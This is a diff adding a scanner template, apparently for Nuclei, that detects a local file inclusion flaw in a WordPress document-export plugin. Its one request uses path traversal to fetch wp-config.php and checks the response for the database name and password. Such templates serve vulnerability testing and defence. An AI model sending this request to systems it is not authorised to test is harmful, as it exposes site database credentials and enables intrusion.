@@ -1,0 +1,29 @@
+id: aspose-words-file-download
+info:
+  name: WordPress Aspose Words Exporter <2.0 - Local File Inclusion
+  severity: high
+  tags:
+  - wordpress
+  - wp-plugin
+  - lfi
+  - aspose
+  - wpscan
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/wp-content/plugins/aspose-doc-exporter/aspose_doc_exporter_download.php?file=../../../wp-config.php'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - DB_NAME
+    - DB_PASSWORD
+  - type: status
+    status:
+    - 200
+fingerprint:
+  technologies:
+  - wordpress
